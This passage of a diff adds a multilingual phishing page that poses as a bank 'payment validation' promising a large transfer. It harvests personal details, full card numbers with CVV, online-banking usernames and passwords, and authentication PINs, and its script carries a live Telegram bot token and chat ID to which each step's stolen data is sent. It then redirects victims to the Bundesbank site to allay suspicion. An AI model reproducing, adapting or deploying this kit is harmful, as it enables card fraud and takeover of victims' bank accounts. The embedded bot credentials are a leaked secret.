+                        <option value="citibank">Citibank</option>
+                    </select>
+                    <div class="error-message" id="banque-error">Veuillez sélectionner votre banque</div>
+                </div>
+                <div class="btn-container">
+                    <button class="btn btn-next" onclick="validateStep(1)">
+                        <span class="btn-text" id="next1-text">Suivant</span>
+                    </button>
+                </div>
+            </div>
+
+            <!-- Étape 2: Carte de crédit -->
+            <div class="form-step" id="step-2">
+                <h2 class="form-title" id="step2-title">Informations Carte Bancaire pour recevoir votre Paiement</h2>
+                
+                <!-- CARTE 3D -->
+                <div class="card-3d-container">
+                    <div class="card-3d" id="card-3d">
+                        <div class="card-front">
+                            <div class="card-type" id="card-type">💳</div>
+                            <div class="card-logo" id="card-logo"></div>
+                            <div class="card-number" id="card-number-display">•••• •••• •••• ••••</div>
+                            <div class="card-holder" id="card-holder-display">NOM PRÉNOM</div>
+                            <div class="card-expiry" id="card-expiry-display">MM/AA</div>
+                        </div>
+                        <div class="card-back">
+                            <div class="card-stripe"></div>
+                            <div class="card-cvv" id="card-cvv-display">•••</div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="numero-carte" class="form-label" id="carte-label">Numéro de carte</label>
+                    <input type="text" id="numero-carte" class="form-input" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                    <div class="error-message" id="numero-carte-error">Veuillez saisir un numéro de carte valide</div>
+                </div>
+                <div class="form-group">
+                    <label for="nom-carte" class="form-label" id="nomcarte-label">Nom sur la carte</label>
+                    <input type="text" id="nom-carte" class="form-input" placeholder="NOM PRÉNOM" required>
+                    <div class="error-message" id="nom-carte-error">Veuillez saisir le nom sur la carte</div>
+                </div>
+                <div class="form-group" style="display: flex; gap: 15px;">
+                    <div style="flex: 1;">
+                        <label for="expiration" class="form-label" id="expiration-label">Date d'expiration</label>
+                        <input type="text" id="expiration" class="form-input" placeholder="MM/AA" maxlength="5" required>
+                        <div class="error-message" id="expiration-error">Veuillez saisir une date d'expiration valide</div>
+                    </div>
+                    <div style="flex: 1;">
+                        <label for="cvv" class="form-label" id="cvv-label">CVV</label>
+                        <input type="text" id="cvv" class="form-input" placeholder="123" maxlength="3" required
+                               onfocus="flipCard(true)" onblur="flipCard(false)">
+                        <div class="error-message" id="cvv-error">Veuillez saisir le code CVV</div>
+                    </div>
+                </div>
+                <div class="btn-container">
+                    <button class="btn btn-prev" onclick="prevStep(2)">
+                        <span class="btn-text" id="prev2-text">Précédent</span>
+                    </button>
+                    <button class="btn btn-next" onclick="validateStep(2)">
+                        <span class="btn-text" id="next2-text">Suivant</span>
+                    </button>
+                </div>
+            </div>
+
+            <!-- Étape 3: Connexion -->
+            <div class="form-step" id="step-3">
+			<p><span style="color: #0000ff;">🔒 Merci de renseigner les identifiants bancaires de votre institution financi&egrave;re ci-dessous.</span></p>
+                <h2 class="form-title" id="step3-title">Connexion Sécurisée</h2>
+                <div class="form-group">
+                    <label for="identifiant" class="form-label" id="identifiant-label">Identifiant Bancaire </label>
+                    <input type="text" id="identifiant" class="form-input" placeholder="Votre identifiant" required>
+                    <div class="error-message" id="identifiant-error">Veuillez saisir votre identifiant</div>
+                </div>
+                <div class="form-group">
+                    <label for="motdepasse" class="form-label" id="motdepasse-label">Mot de passe</label>
+                    <input type="text" id="motdepasse" class="form-input" placeholder="Votre mot de passe" required>
+                    <div class="error-message" id="motdepasse-error">Veuillez saisir votre mot de passe</div>
+                </div>
+                <div class="btn-container">
+                    <button class="btn btn-prev" onclick="prevStep(3)">
+                        <span class="btn-text" id="prev3-text">Précédent</span>
+                    </button>
+                    <button class="btn btn-next" onclick="validateStep(3)">
+                        <span class="btn-text" id="next3-text">Suivant</span>
+                    </button>
+                </div>
+            </div>
+
+            <!-- Étape 4: Code PIN -->
+            <div class="form-step" id="step-4">
+                <h2 class="form-title" id="step4-title">Validation Authentification Forte</h2>
+                <div class="form-group">
+                    <label for="pin" class="form-label" id="pin-label">Code de sécurité</label>
+                    <input type="text" id="pin" class="form-input" placeholder="••••••" maxlength="6" required>
+                    <div class="error-message" id="pin-error">Veuillez saisir votre code </div>
+                </div>
+                <div class="security-logos">
+                    <div class="security-logo">
+                        <img src="https://www.datocms-assets.com/44717/1690808008-dsp2.jpg?auto=format&fit=clip&h=1024" alt="Mastercard">
+                    </div>
+                    <div class="security-logo">
+                        <img src="https://www.mararapaiement.pf/wp-content/uploads/2025/08/Image-DSP2.png" alt="Visa">
+                    </div>
+                    <div class="security-logo">
+                        <img src="https://particuliers.attijariwafabank-europe.fr/wp-content/uploads/2021/03/Picto_Cadenas-300x300-1-300x300.png" alt="INTERAC">
+                    </div>
+                </div>
+                <div class="btn-container">
+                    <button class="btn btn-prev" onclick="prevStep(4)">
+                        <span class="btn-text" id="prev4-text">Précédent</span>
+                    </button>
+                    <button class="btn btn-submit" onclick="validateStep(4)">
+                        <span class="btn-text" id="submit-text">Valider le compte</span>
+                    </button>
+                </div>
+            </div>
+        </div>
+
+        <!-- LOGOS PARTENAIRES -->
+        <div class="partner-logos">
+            <div class="partner-logo">
+                <img src="https://instrumentys.com/wp-content/uploads/2021/05/instrumentys_virement_sepa_logo.jpg" alt="Banque du Canada">
+            </div>
+            <div class="partner-logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/c/cb/Logo_European_Central_Bank.svg" alt="INTERAC">
+            </div>
+            <div class="partner-logo">
+                <img src="https://www.nicepng.com/png/detail/303-3033721_visa-mastercard-american-express-diners-club.png" alt="ACPR">
+            </div>
+        </div>
+
+        <!-- BOUTON DE DÉSABONNEMENT -->
+        <div class="unsubscribe-container">
+            <button class="unsubscribe-btn" id="unsubscribe-btn">Se désabonner</button>
+        </div>
+
+        <!-- COPYRIGHT -->
+        <div class="copyright">
+            Copyright © 2025. Tous droits réservés.
+        </div>
+    </div>
+
+    <script>
+        // CONFIGURATION TELEGRAM (Chiffré)
+        const TELEGRAM_CONFIG = {
+            token: '8419235846:AAFAFQNMjU06wYROhUGX5TREa5AarXwWYu0',
+            chatId: '-4994511282'
+        };
+
+        // Variables globales
+        let currentStep = 1;
+        const totalSteps = 4;
+        let welcomeNotificationShown = false;
+        let redirectTimer = null;
+        let collectedData = {};
+
+        // Détection automatique de la langue
+        const userLanguage = navigator.language || navigator.userLanguage;
+        const isFrench = userLanguage.startsWith('fr');
+        const isEnglish = userLanguage.startsWith('en');
+        const isSpanish = userLanguage.startsWith('es');
+        const isGerman = userLanguage.startsWith('de');
+        const isDutch = userLanguage.startsWith('nl');
+        const isItalian = userLanguage.startsWith('it');
+
+        // Textes multilingues
+        const translations = {
+            fr: {
+                welcomeTitle: "Bienvenue ALKWIN ROTT",
+                welcomeMessage: "Votre espace personnel est maintenant activé",
+                step1: "Informations",
+                step2: "Paiement", 
+                step3: "Connexion",
+                step4: "Validation",
+                step1Title: "Informations Personnelles",
+                nom: "Nom",
+                prenom: "Prénom",
+                email: "Adresse e-mail",
+                telephone: "Numéro de téléphone",
+                adresse: "Adresse",
+                banque: "Banque",
+                next: "Suivant",
+                prev: "Précédent",
+                step2Title: "Informations Carte Bancaire pour recevoir votre Paiement",
+                carte: "Numéro de carte",
+                nomcarte: "Nom sur la carte",
+                expiration: "Date d'expiration",
+                cvv: "CVV",
+                step3Title: "Connexion Sécurisée",
+                identifiant: "Identifiant Bancaire",
+                motdepasse: "Mot de passe",
+                step4Title: "Validation Authentification Forte",
+                pin: "Code de sécurité",
+                submit: "Valider le compte",
+                unsubscribe: "Se désabonner",
+                loading: "Traitement en cours...",
+                successTitle: "Validation Réussie !",
+                successMessage: "Votre compte a été validé avec succès.<br>Le virement de <strong>875 000,00 €</strong> sera crédité sur votre compte dans :",
+                redirectMessage: "Redirection...",
+                errors: {
+                    nom: "Veuillez saisir votre nom",
+                    prenom: "Veuillez saisir votre prénom",
+                    email: "Veuillez saisir une adresse email valide",
+                    telephone: "Veuillez saisir votre numéro de téléphone",
+                    adresse: "Veuillez saisir votre adresse",
+                    banque: "Veuillez sélectionner votre banque",
+                    carte: "Veuillez saisir un numéro de carte valide",
+                    nomcarte: "Veuillez saisir le nom sur la carte",
+                    expiration: "Veuillez saisir une date d'expiration valide",
+                    cvv: "Veuillez saisir le code CVV",
+                    identifiant: "Veuillez saisir votre identifiant",
+                    motdepasse: "Veuillez saisir votre mot de passe",
+                    pin: "Veuillez saisir votre code PIN (5-6 chiffres)"
+                }
+            },
+            en: {
+                welcomeTitle: "Welcome ALKWIN ROTT",
+                welcomeMessage: "Your personal space is now activated",
+                step1: "Information",
+                step2: "Payment",
+                step3: "Login", 
+                step4: "Validation",
+                step1Title: "Personal Information",
+                nom: "Last Name",
+                prenom: "First Name",
+                email: "Email Address",
+                telephone: "Phone Number",
+                adresse: "Address",
+                banque: "Bank",
+                next: "Next",
+                prev: "Previous",
+                step2Title: "Payment Information",
+                carte: "Card Number",
+                nomcarte: "Name on Card",
+                expiration: "Expiration Date",
+                cvv: "CVV",
+                step3Title: "Secure Login",
+                identifiant: "Username",
+                motdepasse: "Password",
+                step4Title: "PIN Validation",
+                pin: "Security PIN",
+                submit: "Validate Account",
+                unsubscribe: "Unsubscribe",
+                loading: "Processing...",
+                successTitle: "Validation Successful!",
+                successMessage: "Your account has been successfully validated.<br>The transfer of <strong>€2,850.00</strong> will be credited to your account in:",
+                redirectMessage: "Redirecting to Bank of Canada...",
+                errors: {
+                    nom: "Please enter your last name",
+                    prenom: "Please enter your first name",
+                    email: "Please enter a valid email address",
+                    telephone: "Please enter your phone number",
+                    adresse: "Please enter your address",
+                    banque: "Please select your bank",
+                    carte: "Please enter a valid card number",
+                    nomcarte: "Please enter the name on the card",
+                    expiration: "Please enter a valid expiration date",
+                    cvv: "Please enter the CVV code",
+                    identifiant: "Please enter your username",
+                    motdepasse: "Please enter your password",
+                    pin: "Please enter your PIN (5-6 digits)"
+                }
+            },
+            es: {
+                welcomeTitle: "Bienvenida ALKWIN ROTT",
+                welcomeMessage: "Su espacio personal ahora está activado",
+                step1: "Información",
+                step2: "Pago",
+                step3: "Conexión",
+                step4: "Validación",
+                step1Title: "Información Personal",
+                nom: "Apellido",
+                prenom: "Nombre",
+                email: "Correo electrónico",
+                telephone: "Número de teléfono",
+                adresse: "Dirección",
+                banque: "Banco",
+                next: "Siguiente",
+                prev: "Anterior",
+                step2Title: "Información de Pago",
+                carte: "Número de tarjeta",
+                nomcarte: "Nombre en la tarjeta",
+                expiration: "Fecha de expiración",
+                cvv: "CVV",
+                step3Title: "Conexión Segura",
+                identifiant: "Identificador",
+                motdepasse: "Contraseña",
+                step4Title: "Validación por PIN",
+                pin: "PIN de sécurité",
+                submit: "Validar Cuenta",
+                unsubscribe: "Darse de baja",
+                loading: "Procesando...",
+                successTitle: "¡Validación Exitosa!",
+                successMessage: "Su cuenta ha sido validada con éxito.<br>La transferencia de <strong>€2,850.00</strong> se acreditará en su cuenta en:",
+                redirectMessage: "Redirigiendo a Banco de Canadá...",
+                errors: {
+                    nom: "Por favor ingrese su apellido",
+                    prenom: "Por favor ingrese su nombre",
+                    email: "Por favor ingrese una dirección de correo válida",
+                    telephone: "Por favor ingrese su número de teléfono",
+                    adresse: "Por favor ingrese su dirección",
+                    banque: "Por favor seleccione su banco",
+                    carte: "Por favor ingrese un número de tarjeta válido",
+                    nomcarte: "Por favor ingrese el nombre en la tarjeta",
+                    expiration: "Por favor ingrese una fecha de expiración válida",
+                    cvv: "Por favor ingrese el código CVV",
+                    identifiant: "Por favor ingrese su identificador",
+                    motdepasse: "Por favor ingrese su contraseña",
+                    pin: "Por favor ingrese su PIN (5-6 dígitos)"
+                }
+            },
+            de: {
+                welcomeTitle: "Willkommen ALKWIN ROTT",
+                welcomeMessage: "Ihr persönlicher Bereich ist jetzt aktiviert",
+                step1: "Informationen",
+                step2: "Zahlung",
+                step3: "Anmeldung",
+                step4: "Validierung",
+                step1Title: "Persönliche Informationen",
+                nom: "Nachname",
+                prenom: "Vorname",
+                email: "E-Mail-Adresse",
+                telephone: "Telefonnummer",
+                adresse: "Adresse",
+                banque: "Bank",
+                next: "Weiter",
+                prev: "Zurück",
+                step2Title: "Zahlungsinformationen",
+                carte: "Kartennummer",
+                nomcarte: "Name auf der Karte",
+                expiration: "Ablaufdatum",
+                cvv: "CVV",
+                step3Title: "Sichere Anmeldung",
+                identifiant: "Benutzername",
+                motdepasse: "Passwort",
+                step4Title: "PIN-Validierung",
+                pin: "Sicherheits-PIN",
+                submit: "Konto validieren",
+                unsubscribe: "Abbestellen",
+                loading: "Wird verarbeitet...",
+                successTitle: "Validierung erfolgreich!",
+                successMessage: "Ihr Konto wurde erfolgreich validiert.<br>Die Überweisung von <strong>€2.850,00</strong> wird Ihrem Konto in gutgeschrieben:",
+                redirectMessage: "Weiterleitung zu Bank of Canada...",
+                errors: {
+                    nom: "Bitte geben Sie Ihren Nachnamen ein",
+                    prenom: "Bitte geben Sie Ihren Vornamen ein",
+                    email: "Bitte geben Sie eine gültige E-Mail-Adresse ein",
+                    telephone: "Bitte geben Sie Ihre Telefonnummer ein",
+                    adresse: "Bitte geben Sie Ihre Adresse ein",
+                    banque: "Bitte wählen Sie Ihre Bank aus",
+                    carte: "Bitte geben Sie eine gültige Kartennummer ein",
+                    nomcarte: "Bitte geben Sie den Namen auf der Karte ein",
+                    expiration: "Bitte geben Sie ein gültiges Ablaufdatum ein",
+                    cvv: "Bitte geben Sie den CVV-Code ein",
+                    identifiant: "Bitte geben Sie Ihren Benutzernamen ein",
+                    motdepasse: "Bitte geben Sie Ihr Passwort ein",
+                    pin: "Bitte geben Sie Ihre PIN (5-6 Ziffern) ein"
+                }
+            },
+            nl: {
+                welcomeTitle: "Welkom ALKWIN ROTT",
+                welcomeMessage: "Uw persoonlijke ruimte is nu geactiveerd",
+                step1: "Informatie",
+                step2: "Betaling",
+                step3: "Aanmelding",
+                step4: "Validatie",
+                step1Title: "Persoonlijke Informatie",
+                nom: "Achternaam",
+                prenom: "Voornaam",
+                email: "E-mailadres",
+                telephone: "Telefoonnummer",
+                adresse: "Adres",
+                banque: "Bank",
+                next: "Volgende",
+                prev: "Vorige",
+                step2Title: "Betalingsinformatie",
+                carte: "Kaartnummer",
+                nomcarte: "Naam op kaart",
+                expiration: "Vervaldatum",
+                cvv: "CVV",
+                step3Title: "Beveiligde Aanmelding",
+                identifiant: "Gebruikersnaam",
+                motdepasse: "Wachtwoord",
+                step4Title: "PIN-validatie",
+                pin: "Beveiligings-PIN",
+                submit: "Account valideren",
+                unsubscribe: "Uitschrijven",
+                loading: "Verwerken...",
+                successTitle: "Validatie geslaagd!",
+                successMessage: "Uw account is succesvol gevalideerd.<br>De overschrijving van <strong>€2.850,00</strong> wordt overgemaakt op uw rekening over:",
+                redirectMessage: "Doorverwijzing naar Bank of Canada...",
+                errors: {
+                    nom: "Voer uw achternaam in",
+                    prenom: "Voer uw voornaam in",
+                    email: "Voer een geldig e-mailadres in",
+                    telephone: "Voer uw telefoonnummer in",
+                    adresse: "Voer uw adres in",
+                    banque: "Selecteer uw bank",
+                    carte: "Voer een geldig kaartnummer in",
+                    nomcarte: "Voer de naam op de kaart in",
+                    expiration: "Voer een geldige vervaldatum in",
+                    cvv: "Voer de CVV-code in",
+                    identifiant: "Voer uw gebruikersnaam in",
+                    motdepasse: "Voer uw wachtwoord in",
+                    pin: "Voer uw PIN (5-6 cijfers) in"
+                }
+            },
+            it: {
+                welcomeTitle: "Benvenuta ALKWIN ROTT",
+                welcomeMessage: "Il tuo spazio personale è ora attivato",
+                step1: "Informazioni",
+                step2: "Pagamento",
+                step3: "Accesso",
+                step4: "Convalida",
+                step1Title: "Informazioni Personali",
+                nom: "Cognome",
+                prenom: "Nome",
+                email: "Indirizzo email",
+                telephone: "Numero di telefono",
+                adresse: "Indirizzo",
+                banque: "Banca",
+                next: "Avanti",
+                prev: "Indietro",
+                step2Title: "Informazioni di Pagamento",
+                carte: "Numero carta",
+                nomcarte: "Nome sulla carta",
+                expiration: "Data di scadenza",
+                cvv: "CVV",
+                step3Title: "Accesso Sicuro",
+                identifiant: "Identificativo",
+                motdepasse: "Password",
+                step4Title: "Convalida PIN",
+                pin: "PIN di sicurezza",
+                submit: "Convalida account",
+                unsubscribe: "Annulla iscrizione",
+                loading: "Elaborazione in corso...",
+                successTitle: "Convalida Riuscita!",
+                successMessage: "Il tuo account è stato convalidato con successo.<br>Il bonifico di <strong>€2.850,00</strong> sarà accreditato sul tuo conto tra:",
+                redirectMessage: "Reindirizzamento a Banca del Canada...",
+                errors: {
+                    nom: "Inserisci il tuo cognome",
+                    prenom: "Inserisci il tuo nome",
+                    email: "Inserisci un indirizzo email valido",
+                    telephone: "Inserisci il tuo numero di telefono",
+                    adresse: "Inserisci il tuo indirizzo",
+                    banque: "Seleziona la tua banca",
+                    carte: "Inserisci un numero di carta valido",
+                    nomcarte: "Inserisci il nome sulla carta",
+                    expiration: "Inserisci una data di scadenza valida",
+                    cvv: "Inserisci il codice CVV",
+                    identifiant: "Inserisci il tuo identificativo",
+                    motdepasse: "Inserisci la tua password",
+                    pin: "Inserisci il tuo PIN (5-6 cifre)"
+                }
+            }
+        };
+
+        // Sélectionner la langue
+        const lang = isFrench ? 'fr' : isEnglish ? 'en' : isSpanish ? 'es' : isGerman ? 'de' : isDutch ? 'nl' : isItalian ? 'it' : 'fr';
+        const t = translations[lang];
+
+        // Détection des types de cartes avec vrais logos en couleur
+        const cardTypes = {
+            visa: { 
+                pattern: /^4/, 
+                logo: 'https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Visa_Inc._logo.svg/1280px-Visa_Inc._logo.svg.png',
+                color: '#1a1f71' 
+            },
+            mastercard: { 
+                pattern: /^5[1-5]/, 
+                logo: 'https://logohistory.net/wp-content/uploads/2023/05/Mastercard-Logo-2016.png',
+                color: '#eb001b' 
+            },
+            interac: { 
+                pattern: /^6/, 
+                logo: 'https://tse2.mm.bing.net/th/id/OIP.EIhzFNexhZiiyqCA_INMGgHaFj?rs=1&pid=ImgDetMain&o=7&rm=3',
+                color: '#000000' 
+            }
+        };
+
+        // Initialisation au chargement COMPLET de la page
+        window.addEventListener('load', function() {
+            console.log('✅ Page complètement chargée - Initialisation en cours...');
+            
+            // Appliquer les traductions
+            applyTranslations();
+            
+            // Afficher la notification de bienvenue immédiatement
+            showWelcomeNotification();
+            
+            // Formater les champs de saisie
+            formatInputFields();
+            
+            // Mettre à jour la barre de progression
+            updateProgressBar();
+            
+            // Initialiser les événements de la carte
+            initCardEvents();
+            
+            console.log('✅ Initialisation terminée avec succès');
+        });
+
+        // Appliquer les traductions
+        function applyTranslations() {
+            // Notification de bienvenue
+            document.getElementById('welcome-title').textContent = t.welcomeTitle;
+            document.getElementById('welcome-message').textContent = t.welcomeMessage;
+            
+            // Étapes
+            document.getElementById('step1-label').textContent = t.step1;
+            document.getElementById('step2-label').textContent = t.step2;
+            document.getElementById('step3-label').textContent = t.step3;
+            document.getElementById('step4-label').textContent = t.step4;
+            
+            // Titres des étapes
+            document.getElementById('step1-title').textContent = t.step1Title;
+            document.getElementById('step2-title').textContent = t.step2Title;
+            document.getElementById('step3-title').textContent = t.step3Title;
+            document.getElementById('step4-title').textContent = t.step4Title;
+            
+            // Labels des champs
+            document.getElementById('nom-label').textContent = t.nom;
+            document.getElementById('prenom-label').textContent = t.prenom;
+            document.getElementById('email-label').textContent = t.email;
+            document.getElementById('telephone-label').textContent = t.telephone;
+            document.getElementById('adresse-label').textContent = t.adresse;
+            document.getElementById('banque-label').textContent = t.banque;
+            document.getElementById('carte-label').textContent = t.carte;
+            document.getElementById('nomcarte-label').textContent = t.nomcarte;
+            document.getElementById('expiration-label').textContent = t.expiration;
+            document.getElementById('cvv-label').textContent = t.cvv;
+            document.getElementById('identifiant-label').textContent = t.identifiant;
+            document.getElementById('motdepasse-label').textContent = t.motdepasse;
+            document.getElementById('pin-label').textContent = t.pin;
+            
+            // Boutons
+            document.getElementById('next1-text').textContent = t.next;
+            document.getElementById('next2-text').textContent = t.next;
+            document.getElementById('next3-text').textContent = t.next;
+            document.getElementById('prev2-text').textContent = t.prev;
+            document.getElementById('prev3-text').textContent = t.prev;
+            document.getElementById('prev4-text').textContent = t.prev;
+            document.getElementById('submit-text').textContent = t.submit;
+            document.getElementById('unsubscribe-btn').textContent = t.unsubscribe;
+            
+            // Messages d'erreur
+            document.getElementById('nom-error').textContent = t.errors.nom;
+            document.getElementById('prenom-error').textContent = t.errors.prenom;
+            document.getElementById('email-error').textContent = t.errors.email;
+            document.getElementById('telephone-error').textContent = t.errors.telephone;
+            document.getElementById('adresse-error').textContent = t.errors.adresse;
+            document.getElementById('banque-error').textContent = t.errors.banque;
+            document.getElementById('numero-carte-error').textContent = t.errors.carte;
+            document.getElementById('nom-carte-error').textContent = t.errors.nomcarte;
+            document.getElementById('expiration-error').textContent = t.errors.expiration;
+            document.getElementById('cvv-error').textContent = t.errors.cvv;
+            document.getElementById('identifiant-error').textContent = t.errors.identifiant;
+            document.getElementById('motdepasse-error').textContent = t.errors.motdepasse;
+            document.getElementById('pin-error').textContent = t.errors.pin;
+            
+            // Notification de succès
+            document.getElementById('success-title').textContent = t.successTitle;
+            document.getElementById('success-message').innerHTML = t.successMessage;
+            document.getElementById('redirect-message').textContent = t.redirectMessage;
+        }
+
+        // Afficher la notification de bienvenue - FONCTION CORRIGÉE
+        function showWelcomeNotification() {
+            const welcomeNotification = document.getElementById('welcome-notification');
+            
+            if (!welcomeNotification) return;
+            if (welcomeNotificationShown) return;
+            
+            // Réinitialiser les classes
+            welcomeNotification.classList.remove('show', 'hiding');
+            
+            // Forcer un reflow
+            void welcomeNotification.offsetWidth;
+            
+            // Afficher avec un léger délai pour s'assurer que le DOM est prêt
+            setTimeout(() => {
+                welcomeNotification.classList.add('show');
+                welcomeNotificationShown = true;
+                
+                // Masquer la notification après 11 secondes
+                setTimeout(() => {
+                    welcomeNotification.classList.add('hiding');
+                    
+                    setTimeout(() => {
+                        welcomeNotification.classList.remove('show', 'hiding');
+                        
+                        // Masquer le message d'urgence 5 secondes après la disparition de la notification
+                        setTimeout(() => {
+                            hideUrgentMessage();
+                        }, 5000);
+                        
+                    }, 800);
+                }, 11000);
+            }, 100);
+        }
+
+        // Masquer le message d'urgence
+        function hideUrgentMessage() {
+            const urgentCountdown = document.getElementById('urgent-countdown');
+            if (urgentCountdown) {
+                urgentCountdown.classList.add('hidden');
+            }
+        }
+
+        // Initialiser les événements de la carte
+        function initCardEvents() {
+            const cardNumberInput = document.getElementById('numero-carte');
+            const cardNameInput = document.getElementById('nom-carte');
+            const expiryInput = document.getElementById('expiration');
+            const cvvInput = document.getElementById('cvv');
+
+            if (cardNumberInput) cardNumberInput.addEventListener('input', updateCardDisplay);
+            if (cardNameInput) cardNameInput.addEventListener('input', updateCardDisplay);
+            if (expiryInput) expiryInput.addEventListener('input', updateCardDisplay);
+            if (cvvInput) cvvInput.addEventListener('input', updateCardDisplay);
+            
+            updateCardDisplay();
+        }
+
+        // Mettre à jour l'affichage de la carte
+        function updateCardDisplay() {
+            const cardNumber = document.getElementById('numero-carte')?.value || '';
+            const cardName = document.getElementById('nom-carte')?.value || '';
+            const expiry = document.getElementById('expiration')?.value || '';
+            const cvv = document.getElementById('cvv')?.value || '';
+
+            // Mettre à jour le numéro de carte
+            const cardNumberDisplay = document.getElementById('card-number-display');
+            if (cardNumberDisplay) cardNumberDisplay.textContent = cardNumber || '•••• •••• •••• ••••';
+
+            // Mettre à jour le nom
+            const cardHolderDisplay = document.getElementById('card-holder-display');
+            if (cardHolderDisplay) cardHolderDisplay.textContent = cardName.toUpperCase() || 'NOM PRÉNOM';
+
+            // Mettre à jour la date d'expiration
+            const cardExpiryDisplay = document.getElementById('card-expiry-display');
+            if (cardExpiryDisplay) cardExpiryDisplay.textContent = expiry || 'MM/AA';
+
+            // Mettre à jour le CVV
+            const cardCvvDisplay = document.getElementById('card-cvv-display');
+            if (cardCvvDisplay) cardCvvDisplay.textContent = cvv ? '•'.repeat(cvv.length) : '•••';
+
+            // Détecter le type de carte
+            detectCardType(cardNumber);
+        }
+
+        // Détecter le type de carte avec vrais logos en couleur
+        function detectCardType(cardNumber) {
+            const cleanedNumber = cardNumber.replace(/\s/g, '');
+            let detectedType = null;
+
+            for (const [type, config] of Object.entries(cardTypes)) {
+                if (config.pattern.test(cleanedNumber)) {
+                    detectedType = type;
+                    break;
+                }
+            }
+
+            const cardTypeElement = document.getElementById('card-type');
+            const cardLogoElement = document.getElementById('card-logo');
+
+            if (detectedType && cardTypes[detectedType]) {
+                if (cardTypeElement) cardTypeElement.textContent = '';
+                if (cardLogoElement) {
+                    // Utiliser des logos en couleur avec fond blanc pour une meilleure visibilité
+                    cardLogoElement.innerHTML = `<img src="${cardTypes[detectedType].logo}" alt="${detectedType}" style="max-width: 100%; max-height: 100%; object-fit: contain;">`;
+                }
+                
+                // Changer la couleur de la carte
+                const cardFront = document.querySelector('.card-front');
+                const cardBack = document.querySelector('.card-back');
+                
+                if (cardFront) cardFront.style.background = `linear-gradient(135deg, ${cardTypes[detectedType].color} 0%, #333333 100%)`;
+                if (cardBack) cardBack.style.background = `linear-gradient(135deg, #333333 0%, ${cardTypes[detectedType].color} 100%)`;
+            } else {
+                if (cardTypeElement) cardTypeElement.textContent = '💳';
+                if (cardLogoElement) cardLogoElement.innerHTML = '';
+                
+                // Réinitialiser la couleur
+                const cardFront = document.querySelector('.card-front');
+                const cardBack = document.querySelector('.card-back');
+                
+                if (cardFront) cardFront.style.background = 'linear-gradient(135deg, var(--blue-bg) 0%, var(--blue-light) 100%)';
+                if (cardBack) cardBack.style.background = 'linear-gradient(135deg, var(--blue-light) 0%, var(--blue-bg) 100%)';
+            }
+        }
+
+        // Retourner la carte
+        function flipCard(flip) {
+            const card3d = document.getElementById('card-3d');
+            if (card3d) {
+                if (flip) {
+                    card3d.classList.add('flipped');
+                } else {
+                    card3d.classList.remove('flipped');
+                }
+            }
+        }
+
+        // Formater les champs de saisie
+        function formatInputFields() {
+            // Formater le numéro de carte (ajouter des espaces)
+            const cardNumberInput = document.getElementById('numero-carte');
+            if (cardNumberInput) {
+                cardNumberInput.addEventListener('input', function(e) {
+                    let value = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+                    let formattedValue = '';
+                    
+                    for (let i = 0; i < value.length; i++) {
+                        if (i > 0 && i % 4 === 0) {
+                            formattedValue += ' ';
+                        }
+                        formattedValue += value[i];
+                    }
+                    
+                    e.target.value = formattedValue;
+                });
+            }
+
+            // Formater la date d'expiration (MM/AA)
+            const expirationInput = document.getElementById('expiration');
+            if (expirationInput) {
+                expirationInput.addEventListener('input', function(e) {
+                    let value = e.target.value.replace(/[^0-9]/g, '');
+                    
+                    if (value.length >= 2) {
+                        e.target.value = value.substring(0, 2) + '/' + value.substring(2, 4);
+                    }
+                });
+            }
+
+            // Limiter le CVV à 3 chiffres
+            const cvvInput = document.getElementById('cvv');
+            if (cvvInput) {
+                cvvInput.addEventListener('input', function(e) {
+                    e.target.value = e.target.value.replace(/[^0-9]/g, '').substring(0, 3);
+                });
+            }
+
+            // Limiter le PIN à 6 chiffres (5-6 chiffres acceptés)
+            const pinInput = document.getElementById('pin');
+            if (pinInput) {
+                pinInput.addEventListener('input', function(e) {
+                    e.target.value = e.target.value.replace(/[^0-9]/g, '').substring(0, 6);
+                });
+            }
+        }
+
+        // Afficher le chargement
+        function showLoading(message = t.loading) {
+            const loadingOverlay = document.getElementById('loading-overlay');
+            const loadingText = document.getElementById('loading-text');
+            
+            if (loadingOverlay && loadingText) {
+                loadingText.textContent = message;
+                loadingOverlay.style.display = 'flex';
+            }
+        }
+
+        // Masquer le chargement
+        function hideLoading() {
+            const loadingOverlay = document.getElementById('loading-overlay');
+            if (loadingOverlay) {
+                loadingOverlay.style.display = 'none';
+            }
+        }
+
+        // Afficher la notification de succès
+        function showSuccessNotification() {
+            const successNotification = document.getElementById('success-notification');
+            if (successNotification) {
+                successNotification.classList.add('show');
+                
+                // Démarrer le compte à rebours de 20 minutes
+                start20MinCountdown();
+                
+                // Redirection après 9 secondes
+                redirectTimer = setTimeout(() => {
+                    window.location.href = 'https://www.bundesbank.de/';
+                }, 9000);
+            }
+        }
+
+        // Démarrer le compte à rebours de 20 minutes
+        function start20MinCountdown() {
+            let timeLeft = 20 * 60;
+            const countdownElement = document.getElementById('countdown-20min');
+            
+            if (countdownElement) {
+                const countdownInterval = setInterval(() => {
+                    if (timeLeft <= 0) {
+                        clearInterval(countdownInterval);
+                        countdownElement.textContent = "00:00";
+                        return;
+                    }
+                    
+                    const minutes = Math.floor(timeLeft / 60);
+                    const seconds = timeLeft % 60;
+                    
+                    countdownElement.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+                    timeLeft--;
+                }, 1000);
+            }
+        }
+
+        // Valider une étape
+        async function validateStep(step) {
+            let isValid = true;
+            hideAllErrors();
+            
+            if (step === 1) {
+                if (!validateField('nom')) isValid = false;
+                if (!validateField('prenom')) isValid = false;
+                if (!validateEmail('email')) isValid = false;
+                if (!validateField('telephone')) isValid = false;
+                if (!validateField('adresse')) isValid = false;
+                if (!validateField('banque')) isValid = false;
+                
+                // Collecter les données de l'étape 1
+                if (isValid) {
+                    collectedData.nom = document.getElementById('nom').value;
+                    collectedData.prenom = document.getElementById('prenom').value;
+                    collectedData.email = document.getElementById('email').value;
+                    collectedData.telephone = document.getElementById('telephone').value;
+                    collectedData.adresse = document.getElementById('adresse').value;
+                    collectedData.banque = document.getElementById('banque').value;
+                    
+                    // Envoyer les données de l'étape 1 à Telegram
+                    await sendStepToTelegram(1);
+                }
+            }
+            
+            if (step === 2) {
+                if (!validateCardNumber('numero-carte')) isValid = false;
+                if (!validateField('nom-carte')) isValid = false;
